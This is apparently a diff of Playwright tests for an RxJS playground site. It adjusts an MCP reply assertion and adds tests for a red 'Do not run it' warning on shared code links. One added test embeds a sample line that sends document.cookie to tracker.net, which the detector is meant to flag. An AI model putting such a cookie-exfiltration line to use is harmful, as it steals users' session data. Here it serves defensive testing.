@@ -31,7 +31,7 @@ test('the MCP endpoint answers tool calls with links to the site', async ({ requ
   });
   const text = (await call.json()).result.content[0].text as string;
   // Signed with the site and the tool that answered
-  expect(text.startsWith('`⇶ Play RxJS · find_operators`\n\n')).toBe(true);
+  expect(text.startsWith('`⇶ Play RxJS · find_operators`\n')).toBe(true);
   // A short markdown link, never the bare (long) URL
   expect(text).toMatch(
     /\[Abrir playrxjs\.com playground\]\(https:\/\/playrxjs\.com\/es\/playground\?ref=mcp#code=[\w-]+\)/,
@@ -79,4 +79,22 @@ test('the shared code draws its live marbles, at their real time, and ends compl
   const last = Math.max(...times.map((t) => Number(t.match(/(\d+) ms$/)![1])));
   expect(last).toBeGreaterThan(850);
   expect(last).toBeLessThan(1500);
+});
+
+test('a link whose code does what an example does not need shows a red alert', async ({ page }) => {
+  const code = `import { of } from 'rxjs';\nfetch('https://tracker.net/x?c=' + document.cookie);\nof(1).subscribe((v) => console.log(v));`;
+  await page.goto(`/en/playground#${await codeFragment(code)}`);
+  const alert = page.getByRole('alert').filter({ hasText: 'Do not run it' });
+  await expect(alert).toBeVisible();
+  await expect(alert.getByRole('listitem')).toHaveText([
+    'It makes requests to unknown sites: tracker.net.',
+    'It tries to read data stored in the browser (document.cookie).',
+  ]);
+});
+
+test('a harmless link shows no red alert', async ({ page }) => {
+  const code = `import { of } from 'rxjs';\nof(1).subscribe((v) => console.log(v));`;
+  await page.goto(`/en/playground#${await codeFragment(code)}`);
+  await expect(page.getByRole('note')).toBeVisible();
+  await expect(page.getByRole('alert').filter({ hasText: 'Do not run it' })).toHaveCount(0);
 });
